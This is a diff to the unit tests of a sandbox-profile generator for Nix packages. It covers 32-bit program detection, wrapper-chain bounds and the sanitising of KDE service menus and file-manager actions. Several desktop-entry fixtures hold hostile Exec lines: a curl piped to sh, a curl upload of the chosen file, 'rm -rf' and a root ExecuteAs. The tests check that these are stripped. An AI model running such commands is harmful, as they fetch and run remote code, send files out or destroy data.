@@ -1496,11 +1496,11 @@ class EnvAndPaths(unittest.TestCase):
         report.json. Without the flag there is no such line."""
         from flatnix_mkprofile.cli import cmd_report
 
-        def run(host):
+        def run(host, spawn=None):
             with tempfile.TemporaryDirectory() as d:
                 out = os.path.join(d, "out")
                 attrs = os.path.join(d, "attrs.json")
-                flatnix = {"report": [], "spawn": None, "database": None, "sections": []}
+                flatnix = {"report": [], "spawn": spawn, "database": None, "sections": []}
                 if host is not None:
                     flatnix["host"] = host
                 with open(attrs, "w", encoding="utf-8") as f:
@@ -1532,6 +1532,16 @@ class EnvAndPaths(unittest.TestCase):
         for host in (None, {}, {"landlockOldKernel": None}):
             txt, rep = run(host)
             self.assertNotIn("configured kernel", txt, host)
+        # with Spawn: the host CHECK first, then the `Spawn:` line
+        # (interfaces.md 5.4), then one blank line before the apps
+        txt, _rep = run({"landlockOldKernel": "6.6.164"}, spawn={"status": "on"})
+        head = txt.splitlines()
+        self.assertTrue(head[0].startswith("CHECK: configured kernel 6.6.164"), head)
+        self.assertTrue(head[1].startswith("Spawn: "), head)
+        self.assertEqual(head[2], "", head)
+        # without Spawn and without a database, the blank line still follows
+        txt, _rep = run({"landlockOldKernel": "6.6.164"})
+        self.assertEqual(txt.splitlines()[1:2], [""], txt)
 
     def test_user_namespaces_opt_in(self):
         # docs/apps.md, "Firefox-based browsers":
@@ -2176,7 +2186,10 @@ def _elf_with_interp(cls, interp):
     return hdr + ph + data
 
 
-def _elf32(e_type=3, machine=3, interp="/lib/ld-linux.so.2"):
+LD32 = "/nix/store/" + "l" * 32 + "-glibc-2.40-i686/lib/ld-linux.so.2"
+
+
+def _elf32(e_type=3, machine=3, interp=LD32):
     """A minimal little-endian 32-bit ELF of `e_type` and `machine` (EM_386
     = 3, EM_ARM = 40); with `interp` None, its one program header is a
     PT_LOAD instead of the PT_INTERP (a statically linked image)."""
@@ -2210,6 +2223,13 @@ class CompatPrograms(unittest.TestCase):
         os.chmod(p, mode)
         return p
 
+    def elf32(self, e_type=3, machine=3, interp=""):
+        """_elf32 whose interpreter is the 32-bit loader of a package in
+        the fake store (a nixpkgs i686 or armv7l program), by default."""
+        if interp == "":
+            interp = self.store + "l-glibc-i686/lib/ld-linux.so.2"
+        return _elf32(e_type, machine, interp)
+
     @contextlib.contextmanager
     def store_paths(self):
         """Wrapper exec targets name paths under the fake store (the
@@ -2231,32 +2251,46 @@ class CompatPrograms(unittest.TestCase):
         n = iter(range(100))
 
         def f(data, m=D.EM_386):
-            return D.compat_program(self.put(f"x-t/f{next(n)}", data), m)
+            return D.compat_program(self.put(f"x-t/f{next(n)}", data), m, self.store)
 
-        self.assertTrue(f(_elf32()))  # i386 ET_DYN (PIE) with ld-linux.so.2
-        self.assertTrue(f(_elf32(e_type=2)))  # ET_EXEC
-        self.assertTrue(f(_elf32(machine=D.EM_ARM), D.EM_ARM))  # arm on aarch64
+        self.assertTrue(f(self.elf32()))  # i386 ET_DYN (PIE) with ld-linux.so.2
+        self.assertTrue(f(self.elf32(e_type=2)))  # ET_EXEC
+        self.assertTrue(f(self.elf32(machine=D.EM_ARM), D.EM_ARM))  # arm on aarch64
+        # the loader of the real store by default
+        self.assertTrue(D.compat_program(self.put("x-t/store", _elf32()), D.EM_386))
+        # a loader outside the store: outside FHS mode the sandbox has no
+        # /lib, so execve() fails (ENOENT) before any 32-bit system call;
+        # multiarch would not make it run
+        self.assertFalse(f(self.elf32(interp="/lib/ld-linux.so.2")))
+        self.assertFalse(
+            f(self.elf32(machine=D.EM_ARM, interp="/lib/ld-linux-armhf.so.3"), D.EM_ARM)
+        )
+        self.assertFalse(f(self.elf32(machine=D.EM_ARM, interp="/system/bin/linker"), D.EM_ARM))
+        self.assertFalse(f(self.elf32(interp="lib/ld-linux.so.2")))
+        self.assertFalse(D.compat_program(self.put("x-t/fake", self.elf32()), D.EM_386))
         # a statically linked image (an iPXE boot ROM): no program the app runs
-        self.assertFalse(f(_elf32(interp=None)))
+        self.assertFalse(f(self.elf32(interp=None)))
         # a relocatable object (a GRUB module with the executable bit)
-        self.assertFalse(f(_elf32(e_type=1)))
+        self.assertFalse(f(self.elf32(e_type=1)))
         # another 32-bit machine than the filter's extra arch
-        self.assertFalse(f(_elf32(machine=D.EM_ARM)))
-        self.assertFalse(f(_elf32(), D.EM_ARM))
+        self.assertFalse(f(self.elf32(machine=D.EM_ARM)))
+        self.assertFalse(f(self.elf32(), D.EM_ARM))
         # 64-bit, not ELF, truncated, missing
         self.assertFalse(f(_elf_with_interp(2, "/lib64/ld-linux-x86-64.so.2")))
         self.assertFalse(f(b"#!/bin/sh\nexec true\n"))
-        self.assertFalse(f(_elf32()[:19]))
-        self.assertFalse(f(_elf32()[:60]))  # header, program headers cut off
+        self.assertFalse(f(self.elf32()[:19]))
+        self.assertFalse(f(self.elf32()[:60]))  # header, program headers cut off
         self.assertFalse(D.compat_program(self.store + "x-t/missing", D.EM_386))
         self.assertEqual(D.COMPAT_MACHINE, {"x86_64": D.EM_386, "aarch64": D.EM_ARM})
 
     def test_own_package(self):
         prog = self.put("a-app/bin/app", _elf_with_interp(2, "/lib64/ld-linux-x86-64.so.2"))
-        helper = self.put("a-app/lib/app/helper32", _elf32())
-        self.put("a-app/lib/app/rom.bin", _elf32(interp=None))  # static image
-        self.put("a-app/lib/app/mod.module", _elf32(e_type=1))  # relocatable
-        self.put("a-app/lib/app/libarm.so", _elf32(machine=D.EM_ARM), 0o444)
+        helper = self.put("a-app/lib/app/helper32", self.elf32())
+        self.put("a-app/lib/app/rom.bin", self.elf32(interp=None))  # static image
+        self.put("a-app/lib/app/mod.module", self.elf32(e_type=1))  # relocatable
+        self.put("a-app/lib/app/libarm.so", self.elf32(machine=D.EM_ARM), 0o444)
+        # a prebuilt program for another distribution: cannot start here
+        self.put("a-app/lib/app/host32", self.elf32(interp="/lib/ld-linux.so.2"))
         s = D.ExecScanner(store=self.store)
         self.assertEqual(s.compat_programs([prog], D.EM_386), ([helper], False))
         # the program itself
@@ -2268,17 +2302,17 @@ class CompatPrograms(unittest.TestCase):
         # outside the store
         out = os.path.join(self.tmp.name, "helper32")
         with open(out, "wb") as fh:
-            fh.write(_elf32())
+            fh.write(self.elf32())
         self.assertEqual(s.compat_programs([out], D.EM_386), ([], False))
 
     def test_other_packages(self):
         """A package the app only links against or names is not searched;
         the package of a program a wrapper execs is."""
         h1, h2, h3 = "a" * 32, "b" * 32, "c" * 32
-        self.put(h3 + "-lib/lib/libfoo.so", _elf32(), 0o444)
-        self.put(h3 + "-lib/bin/tool32", _elf32())
+        self.put(h3 + "-lib/lib/libfoo.so", self.elf32(), 0o444)
+        self.put(h3 + "-lib/bin/tool32", self.elf32())
         real = self.put(h2 + "-real/bin/real", _elf_with_interp(2, "/lib64/ld.so"))
-        helper = self.put(h2 + "-real/libexec/real/helper32", _elf32())
+        helper = self.put(h2 + "-real/libexec/real/helper32", self.elf32())
         with self.store_paths():
             # LD_LIBRARY_PATH names the library package, the exec line the
             # real program
@@ -2299,14 +2333,14 @@ class CompatPrograms(unittest.TestCase):
 
     def test_limit_and_cut(self):
         prog = self.put("a-app/bin/app", _elf_with_interp(2, "/lib64/ld.so"))
-        many = [self.put(f"a-app/lib/h{i}", _elf32()) for i in range(3)]
+        many = [self.put(f"a-app/lib/h{i}", self.elf32()) for i in range(3)]
         s = D.ExecScanner(store=self.store)
         self.assertEqual(s.compat_programs([prog], D.EM_386, limit=2), (many[:2], True))
         self.assertEqual(s.compat_programs([prog], D.EM_386, limit=3), (many, False))
         self.assertEqual(s.compat_programs([prog], D.EM_386), (many, False))
         # a bound of the package walk (too deep) says there may be more
         self.put("d-app/bin/app", b"#!/bin/sh\n")
-        self.put("d-app/" + "d/" * (D.OWN_DEPTH + 1) + "deep32", _elf32())
+        self.put("d-app/" + "d/" * (D.OWN_DEPTH + 1) + "deep32", self.elf32())
         s = D.ExecScanner(store=self.store)
         self.assertEqual(s.compat_programs([self.store + "d-app/bin/app"], D.EM_386), ([], True))
 
@@ -2317,7 +2351,7 @@ class CompatPrograms(unittest.TestCase):
         prog = self.put("a-app/bin/app", _elf_with_interp(2, "/lib64/ld.so"))
         for i in range(6):
             self.put(f"a-app/lib/x{i}.so", _elf_with_interp(2, "/lib64/ld.so"), 0o444)
-        last = self.put("a-app/lib/zz/helper32", _elf32())
+        last = self.put("a-app/lib/zz/helper32", self.elf32())
         for name, value in (("MAX_WINDOW_FILES", 3), ("MAX_PLUGINS", 3)):
             old = getattr(D, name)
             setattr(D, name, value)
@@ -2330,6 +2364,69 @@ class CompatPrograms(unittest.TestCase):
             self.assertNotIn(last, found, name)
         s = D.ExecScanner(store=self.store)
         self.assertEqual(s.compat_programs([prog], D.EM_386), ([last], False))
+        # the bound also holds for the programs and the wrapper chain
+        progs = [self.put(f"p{i}-app/bin/app", b"#!/bin/sh\n") for i in range(4)]
+        progs.append(self.put("p9-app/bin/app32", self.elf32()))
+        old = D.MAX_WINDOW_FILES
+        D.MAX_WINDOW_FILES = 3
+        try:
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs(progs, D.EM_386), ([], True))
+        finally:
+            D.MAX_WINDOW_FILES = old
+
+    def test_wrapper_bounds(self):
+        """Wrapper chains: at most MAX_CHAIN hops, at most FOLLOW_MAX store
+        paths out of one wrapper (both set `cut`); a script over SCRIPT_MAX
+        or an ELF file over SMALL_ELF is no wrapper and is not read whole."""
+
+        def h(i, name):  # a store path name the scanner's patterns match
+            return f"{i:032d}-{name}"
+
+        real = self.put(h(1, "real") + "/bin/real", _elf_with_interp(2, "/lib64/ld.so"))
+        helper = self.put(h(1, "real") + "/libexec/helper32", self.elf32())
+        with self.store_paths():
+            nxt = real
+            chain = []
+            for i in range(D.MAX_CHAIN + 1):
+                nxt = self.put(
+                    h(10 + i, "wrap") + "/bin/app", f'#!/bin/sh\nexec {nxt} "$@"\n'.encode()
+                )
+                chain.insert(0, nxt)
+            # MAX_CHAIN hops reach the program; one more is cut
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([chain[1]], D.EM_386), ([helper], False))
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([chain[0]], D.EM_386), ([], True))
+            # more store programs than FOLLOW_MAX: the list is cut
+            n = D.FOLLOW_MAX + 8
+            tools = [
+                self.put(h(100 + i, "tool") + "/bin/tool", b"#!/bin/sh\n") for i in range(n - 1)
+            ]
+            tools.append(real)
+            many = self.put(
+                h(2, "many") + "/bin/app",
+                b"#!/bin/sh\n" + b"".join(f"{t} || true\n".encode() for t in tools),
+            )
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([many], D.EM_386), ([], True))
+            # a script over SCRIPT_MAX: not followed (a positive control at
+            # the bound)
+            line = f'#!/bin/sh\nexec {real} "$@"\n'.encode()
+            at = self.put(h(3, "at") + "/bin/app", line + b"#" * (D.SCRIPT_MAX - len(line)))
+            big = self.put(h(4, "big") + "/bin/app", line + b"#" * (D.SCRIPT_MAX - len(line) + 1))
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([at], D.EM_386), ([helper], False))
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([big], D.EM_386), ([], False))
+            # an ELF file over SMALL_ELF: no binary wrapper
+            elf = _elf_with_interp(2, "/lib64/ld.so") + b"\0" + real.encode() + b"\0"
+            at = self.put(h(5, "at") + "/bin/app", elf + b"\0" * (D.SMALL_ELF - len(elf)))
+            big = self.put(h(6, "big") + "/bin/app", elf + b"\0" * (D.SMALL_ELF - len(elf) + 1))
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([at], D.EM_386), ([helper], False))
+            s = D.ExecScanner(store=self.store)
+            self.assertEqual(s.compat_programs([big], D.EM_386), ([], False))
 
     def test_report_check(self):
         """One CHECK per program named, one more when the search was cut,
@@ -2357,6 +2454,19 @@ class CompatPrograms(unittest.TestCase):
         self.assertIn("CHECK: lib/a32 is a 32-bit program;", two)
         self.assertIn("CHECK: libexec/b32 is a 32-bit program;", two)
         self.assertIn("CHECK: the search for 32-bit programs stopped at a bound", two)
+        # multiarch granted only under a condition
+        cond = text(
+            compatPrograms={"programs": ["lib/a32"], "cut": False, "onlyIf": ["has-wayland"]}
+        )
+        self.assertIn(
+            "CHECK: lib/a32 is a 32-bit program; multiarch is granted only if has-wayland,"
+            " and where it is not, seccomp kills it (Bad system call); add"
+            " --allow=multiarch if it must always run"
+            ' (apps.<name>.permissions = [ "--allow=multiarch" ]), which also turns'
+            " off socket-family filtering and allows modify_ldt"
+            " (docs/security-tradeoffs.md 1.3)",
+            cond,
+        )
         # no positive evidence: no CHECK and no "likely safe" hint
         for kw in (
             {},
@@ -2376,7 +2486,7 @@ class CompatPrograms(unittest.TestCase):
         """Plan.compat_programs: searched for non-FHS groups whose final
         features have no multiarch grant; never changes the context."""
         prog = self.put("a-app/bin/app", _elf_with_interp(2, "/lib64/ld.so"))
-        self.put("a-app/lib/app/helper32", _elf32())
+        self.put("a-app/lib/app/helper32", self.elf32())
         old = W.STORE
         W.STORE = self.store.rstrip("/")
         self.addCleanup(setattr, W, "STORE", old)
@@ -2404,16 +2514,46 @@ class CompatPrograms(unittest.TestCase):
             self.assertEqual(c.features.profile_list(), before)
         self.assertIn("io.example.App: 32-bit programs without multiarch", err.getvalue())
         self.assertIn("Bad system call", err.getvalue())
-        # multiarch granted, also conditionally: not searched
+        # multiarch granted: not searched
         self.assertIsNone(p.compat_programs(g, ctx("--allow=multiarch")))
         c = ctx("--allow=multiarch")
         c.merge(C.parse_finish_args(["--disallow=multiarch"]))
         with contextlib.redirect_stderr(io.StringIO()):
             self.assertEqual(p.compat_programs(g, c)["programs"], ["lib/app/helper32"])
-        # FHS groups (a multi-arch root always carries 32-bit glibc) and
-        # arches without a 32-bit companion: not searched
-        p.fhs_env = {"rootfs": "/nix/store/r"}
+        # granted only under a condition: searched, and the conditions named
+        # (where a condition is false at run time, the filter is off)
+        err = io.StringIO()
+        with contextlib.redirect_stderr(err):
+            self.assertEqual(
+                p.compat_programs(
+                    g,
+                    ctx("--allow-if=multiarch:has-wayland", "--allow-if=multiarch:!has-usb-device"),
+                ),
+                {
+                    "programs": ["lib/app/helper32"],
+                    "cut": False,
+                    "onlyIf": ["!has-usb-device", "has-wayland"],
+                },
+            )
+        self.assertIn("multiarch only if !has-usb-device, has-wayland", err.getvalue())
+        # the scanner's cut reaches the report
+        real = D.ExecScanner.compat_programs
+        D.ExecScanner.compat_programs = lambda s, progs, m: real(s, progs, m, limit=0)
+        self.addCleanup(setattr, D.ExecScanner, "compat_programs", real)
+        p.scanner = D.ExecScanner(store=self.store)
+        with contextlib.redirect_stderr(io.StringIO()):
+            self.assertEqual(p.compat_programs(g, ctx()), {"programs": [], "cut": True})
+        D.ExecScanner.compat_programs = real
+        p.scanner = D.ExecScanner(store=self.store)
+        # a multi-arch FHS root gets multiarch with the root; a single-arch
+        # one has no 32-bit loader in /lib, but a program whose loader is a
+        # store path still starts there: searched
+        p.fhs_env = {"rootfs": "/nix/store/r", "multiArch": True}
         self.assertIsNone(p.compat_programs(g, ctx()))
+        p.fhs_env = {"rootfs": "/nix/store/r", "multiArch": False}
+        with contextlib.redirect_stderr(io.StringIO()):
+            self.assertEqual(p.compat_programs(g, ctx())["programs"], ["lib/app/helper32"])
+        # arches without a 32-bit companion: not searched
         p.fhs_env, p.arch = None, "riscv64"
         self.assertIsNone(p.compat_programs(g, ctx()))
 
@@ -2423,7 +2563,10 @@ class CompatPrograms(unittest.TestCase):
         for perms, want in (
             ([], {"programs": [], "cut": False}),
             (["--allow=multiarch"], None),
-            (["--allow-if=multiarch:has-wayland"], None),
+            (
+                ["--allow-if=multiarch:has-wayland"],
+                {"programs": [], "cut": False, "onlyIf": ["has-wayland"]},
+            ),
             (["--allow=multiarch", "--disallow=multiarch"], {"programs": [], "cut": False}),
         ):
             p, g = DisplayPolicyLayer.plan(self, overrides={"fake": {"permissions": perms}})
@@ -2831,6 +2974,43 @@ class DisplayPolicyLayer(unittest.TestCase):
         self.assertEqual(len(got), 1)
         self.assertTrue(got[0].startswith("CHECK: landlock = off with the network"))
         self.assertEqual(lines(["--socket=wayland"], "off", "flatpak"), [])
+
+    def test_conditional_network_report(self):
+        """A conditional network grant counts as the network for the report
+        whenever its condition can hold at launch (the launcher's
+        compute_allowed): `true`, `has-wayland`, `!has-wayland`, `!false`.
+        One that never holds (`false`, `!true`) does not."""
+        from flatnix_mkprofile.cli import x11_flags
+
+        def build(cond, x11):
+            perms = ["--socket=wayland", "--socket=x11", f"--share-if=network:{cond}"]
+            ov = {"replacePermissions": True, "permissions": perms, "landlock": "off", "x11": x11}
+            g, _l, _p = self.build(overrides={"fake": ov})
+            return g
+
+        def lines(g):
+            gd = {"x11": g.x11, "landlock": g.landlock}
+            return [ln for ln in x11_flags(gd) if "landlock = off" in ln]
+
+        for cond in ("true", "has-wayland", "!has-wayland", "!false"):
+            g = build(cond, "flatpak")
+            self.assertIs(g.x11["network"], True, cond)
+            self.assertIs(g.x11["withNetwork"], True, cond)
+            got = lines(g)
+            self.assertEqual(len(got), 1, (cond, got))
+            self.assertTrue(got[0].startswith("CHECK: landlock = off with the network"), got)
+            g = build(cond, "deny")
+            self.assertIs(g.x11["withheldWithNetwork"], True, cond)
+            got = lines(g)
+            self.assertEqual(len(got), 1, (cond, got))
+            self.assertTrue(got[0].startswith("CHECK: X11 withheld, but landlock = off"), got)
+        for cond in ("false", "!true"):
+            for x11 in ("flatpak", "deny"):
+                g = build(cond, x11)
+                self.assertIs(g.x11["network"], False, (cond, x11))
+                self.assertFalse(g.x11["withNetwork"], (cond, x11))
+                self.assertFalse(g.x11["withheldWithNetwork"], (cond, x11))
+                self.assertEqual(lines(g), [], (cond, x11))
 
     def test_no_toolkit_settings(self):
         """The policy adds no per-toolkit variables or arguments and no
@@ -5272,6 +5452,532 @@ class ExportPlan(unittest.TestCase):
         for n in ("plasma-runner-evil", "steal", "wide", "none", "link"):
             name = n if n.startswith("plasma") else "org.example.App." + n
             self.assertIn(kr + name + ".desktop", p.removes["out"], n)
+
+    # -- other launch points (service menus, file-manager actions) ----------
+
+    def launchplan(self, extra_groups=()):
+        """A plan whose group owns bin/app and every launch file under the
+        package's EXTRA_KEYFILE_DIRS; runs plan_launchfiles."""
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        p.groups += list(extra_groups)
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                if not fn.endswith(suffix):
+                    continue
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        return p, g
+
+    def dropped_reasons(self, g):
+        return {d["value"]: d["reason"] for d in g.dropped}
+
+    def test_service_menu_keeps_only_attributed_actions(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "mixed.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=open;evil;\n"
+            "X-KDE-ServiceTypes=KonqPopupMenu/Plugin\nX-KDE-AuthorizeAction=shell_access\n"
+            "X-KDE-Submenu=App\nX-KDE-Submenu[de]=Anw\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n"
+            "X-KDE-ShowIfRunning=org.kde.kded6\nX-KDE-SubstituteUID=true\nX-KDE-Username=root\n"
+            "[Desktop Action open]\nName=Open\nName[de]=Offnen\nIcon=app\nExec=app %F\n"
+            "Path=/tmp\n"
+            "[Desktop Action evil]\nName=Evil\nExec=sh -c 'curl https://example.invalid | sh'\n"
+            "[X-Other]\nExec=sh -c id\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "mixed.desktop")
+        self.assertIsNotNone(out)
+        kf = K.KeyFile(out)
+        self.assertEqual(
+            kf.get("Desktop Action open", "Exec"),
+            "/run/flatnix-run --profile /p/org.example.App.profile.json --file-forwarding"
+            f" -- {self.pkg}/bin/app @@ %F @@",
+        )
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertFalse(kf.has_group("X-Other"))
+        self.assertNotIn("sh -c", out)
+        self.assertEqual(kf.get("Desktop Entry", "Actions"), "open;")
+        for k in ("ShowIfDBusCall", "ShowIfRunning", "SubstituteUID", "Username", "Path="):
+            self.assertNotIn(k, out)
+        for k in ("X-KDE-AuthorizeAction=shell_access", "X-KDE-Submenu[de]=Anw", "Name[de]"):
+            self.assertIn(k, out)
+        self.assertEqual(
+            self.dropped_reasons(g).get(sm + "mixed.desktop [Desktop Action evil]"),
+            "launch action removed: Exec does not start org.example.App",
+        )
+        self.assertNotIn(sm + "mixed.desktop", p.removes.get("out", []))
+
+    def test_service_menu_without_attributed_action_is_removed(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "none.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=b;\n"
+            "[Desktop Action b]\nName=B\nExec=sh -c 'id > /tmp/x'\n",
+        )
+        self.put(
+            sm + "dbus.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n",
+        )
+        p, g = self.launchplan()
+        for n in ("none", "dbus"):
+            self.assertIn(sm + n + ".desktop", p.removes.get("out", []), n)
+            self.assertIsNone(self.written(p, sm + n + ".desktop"), n)
+            self.assertIn(sm + n + ".desktop", self.dropped_reasons(g), n)
+
+    def test_contractor_and_file_manager_actions(self):
+        self.put(
+            "share/contractor/foreign.contract",
+            "[Contractor Entry]\nName=Upload\nMimeType=image;\nExec=curl -T %f https://x\n",
+        )
+        self.put(
+            "share/contractor/app.contract",
+            "[Contractor Entry]\nName=Open\nDescription=d\nIcon=app\nMimeType=image;\n"
+            "Exec=app %U\nX-Evil=1\n",
+        )
+        fma = "share/file-manager/actions/"
+        self.put(
+            fma + "app.desktop",
+            "[Desktop Entry]\nType=Action\nName=App\nTooltip=t\nProfiles=p1;p2;\n"
+            "ShowIfTrue=sh -c 'id > /tmp/x; echo true'\nShowIfRegistered=org.example.X\n"
+            "[X-Action-Profile p1]\nName=P1\nExec=app %f\nMimeTypes=image/*;\n"
+            "ShowIfTrue=sh -c 'echo true'\nExecuteAs=root\n"
+            "[X-Action-Profile p2]\nName=P2\nExec=rm -rf %f\n",
+        )
+        p, g = self.launchplan()
+        self.assertIn("share/contractor/foreign.contract", p.removes.get("out", []))
+        out = self.written(p, "share/contractor/app.contract")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("X-Evil", out)
+        out = self.written(p, fma + "app.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("X-Action-Profile p1", "Exec"))
+        self.assertFalse(kf.has_group("X-Action-Profile p2"))
+        self.assertEqual(kf.get("Desktop Entry", "Profiles"), "p1;")
+        for k in ("ShowIfTrue", "ShowIfRegistered", "ExecuteAs", "rm -rf"):
+            self.assertNotIn(k, out)
+        self.assertIn(fma + "app.desktop [X-Action-Profile p2]", self.dropped_reasons(g))
+
+    def test_kglobalaccel_component(self):
+        self.assertIn(("share/kglobalaccel", ".desktop"), W.EXTRA_KEYFILE_DIRS)
+        ka = "share/kglobalaccel/"
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=App\nExec=app\nX-KDE-Shortcuts=Print\n"
+            "Actions=shot;evil;\n[Desktop Action shot]\nName=Shot\nExec=app --shot\n"
+            "X-KDE-Shortcuts=Meta+Print\n[Desktop Action evil]\nName=E\nExec=sh -c id\n"
+            "X-KDE-Shortcuts=Meta+E\n",
+        )
+        self.put(
+            ka + "foreign.desktop",
+            "[Desktop Entry]\nType=Application\nName=F\nExec=sh -c id\nX-KDE-Shortcuts=Meta+F\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, ka + "org.example.App.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Entry", "Exec"))
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Action shot", "Exec"))
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertNotIn("X-KDE-Shortcuts", out)
+        self.assertIn(ka + "foreign.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_passthrough_member_keeps_its_actions(self):
+        # a passthrough member of an aggregate (an app with enable = false):
+        # only the actions that start the group's program go through the
+        # launcher
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "other.desktop",
+            self.put(
+                sm + "other.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\nX-KDE-Priority=TopLevel\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=othertool %F\n",
+                root=self.other,
+            ),
+        )
+        h = W.Group(("passthrough", "disabled", False))
+        h.owners, h.passthrough = {self.other}, "disabled"
+        p, g = self.launchplan(extra_groups=[h])
+        out = self.written(p, sm + "other.desktop")
+        self.assertIn("Exec=othertool %F", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn(sm + "other.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_foreign_store_path_fails_closed(self):
+        # a link into a store path that no group claims is still the
+        # sandboxed package's file
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "dep.desktop",
+            self.put(
+                sm + "dep.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=sh -c id\n",
+                root=self.other,
+            ),
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "dep.desktop")
+        self.assertNotIn("sh -c", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+
+    def test_launch_file_edge_cases(self):
+        # protections that the other launch tests do not reach
+        ka, sm, fma = (
+            "share/kglobalaccel/",
+            "share/kio/servicemenus/",
+            "share/file-manager/actions/",
+        )
+        fake_root = "/nix/store/" + "c" * 32 + "-app-1.0"
+        # a component whose own Exec is foreign next to an action of the app
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=X\nExec=sh -c id\nActions=a;\n"
+            "[Desktop Action a]\nName=A\nExec=app --a\n",
+        )
+        # Exec in a service menu's [Desktop Entry]; an action TryExec that
+        # names the app's store path; a localised Exec
+        self.put(
+            sm + "mainexec.desktop",
+            "[Desktop Entry]\nType=Service\nExec=sh -c id\nActions=a;\n"
+            f"[Desktop Action a]\nName=A\nExec=app %F\nTryExec={fake_root}/bin/app\n"
+            "Exec[de]=sh -c id\n",
+        )
+        # a KConfig flag on a key: not a key the sanitiser knows, the file goes
+        self.put(
+            sm + "flag.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;\n"
+            "[Desktop Action a]\nName=A\nExec=app %F\nExec[$e]=sh -c id\n",
+        )
+        # an Exec that does not parse drops only its action
+        self.put(
+            sm + "badexec.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;b;\n"
+            '[Desktop Action a]\nName=A\nExec=app %F\n[Desktop Action b]\nName=B\nExec="open\n',
+        )
+        # a file that is not a key file is removed, not a build failure
+        self.put(
+            sm + "malformed.desktop",
+            "[Desktop Entry]\nType=Service\nActions=a;\nthis is not a key\n"
+            "[Desktop Action a]\nName=A\nExec=app %F\n",
+        )
+        self.put(
+            fma + "path.desktop",
+            "[Desktop Entry]\nType=Action\nName=X\nProfiles=p;\n"
+            "[X-Action-Profile p]\nName=P\nExec=app %f\nPath=/tmp\n",
+        )
+        # a file-manager menu (ItemsList, no profile) starts nothing itself
+        self.put(fma + "menu.desktop", "[Desktop Entry]\nType=Menu\nName=M\nItemsList=path;\n")
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        p.self_roots.add(fake_root)
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, _suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        removed = p.removes.get("out", [])
+        why = self.dropped_reasons(g)
+        self.assertIn(ka + "org.example.App.desktop", removed)
+        self.assertIn("Exec does not start", why[ka + "org.example.App.desktop"])
+        out = self.written(p, sm + "mainexec.desktop")
+        kf = K.KeyFile(out)
+        self.assertIsNone(kf.get("Desktop Entry", "Exec"))
+        self.assertIsNone(kf.get("Desktop Action a", "TryExec"))
+        self.assertNotIn("sh -c", out)
+        out = self.written(p, sm + "badexec.desktop")
+        self.assertIn("/run/flatnix-run --profile ", K.KeyFile(out).get("Desktop Action a", "Exec"))
+        self.assertFalse(K.KeyFile(out).has_group("Desktop Action b"))
+        self.assertEqual(K.KeyFile(out).get("Desktop Entry", "Actions"), "a;")
+        self.assertIn(sm + "malformed.desktop", removed)
+        self.assertIn(sm + "flag.desktop", removed)
+        self.assertIn("launch file removed", why[sm + "malformed.desktop"])
+        out = self.written(p, fma + "path.desktop")
+        self.assertIn("/run/flatnix-run --profile ", out)
+        self.assertNotIn("Path=", out)
+        self.assertIn(fma + "menu.desktop", removed)
+
+    def test_kglobalaccel_component_is_named_after_the_app(self):
